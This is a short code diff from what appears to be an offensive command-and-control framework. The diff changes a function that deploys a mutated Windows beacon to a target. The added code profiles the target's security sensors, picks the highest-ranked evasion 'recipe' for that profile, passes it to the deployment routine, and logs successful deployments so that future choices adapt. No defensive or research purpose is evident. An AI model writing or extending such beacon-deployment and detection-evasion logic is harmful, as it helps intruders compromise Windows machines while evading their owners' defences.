@@ -1982,7 +1982,20 @@ def _deploy_windows_beacon_mutation(
         if not fallback_enabled(payload):
             tlog("[handoff] mutation fallback disabled (loop_windows_mutation_fallback)")
             return False
-        return bool(
+        recipe_id = ""
+        profile: dict = {}
+        try:
+            from modules import sensor_priors
+            from modules.loop import sensor_profile
+
+            profile = sensor_profile.build_sensor_profile("", sessions_dir=sessions_dir)
+            ranked = sensor_priors.preferred_recipes(profile)
+            if ranked:
+                recipe_id = str(ranked[0].get("recipe_id", "") or "")
+                tlog(f"[handoff] sensor priors select recipe {recipe_id} (tier={ranked[0].get('tier')})")
+        except Exception:
+            recipe_id = ""
+        deployed = bool(
             run_windows_mutation_fallback(
                 payload,
                 tlog,
@@ -1990,8 +2003,17 @@ def _deploy_windows_beacon_mutation(
                 target,
                 client_id=client_id,
                 code_log=code_log,
+                recipe_id=recipe_id,
             )
         )
+        if deployed and recipe_id:
+            try:
+                from modules import sensor_priors
+
+                sensor_priors.record_field_observation(recipe_id=recipe_id, profile=profile, success=True)
+            except Exception:
+                pass
+        return deployed
     except Exception as exc:
         tlog(f"[handoff] mutation fallback failed: {str(exc)[:200]}")
         return False
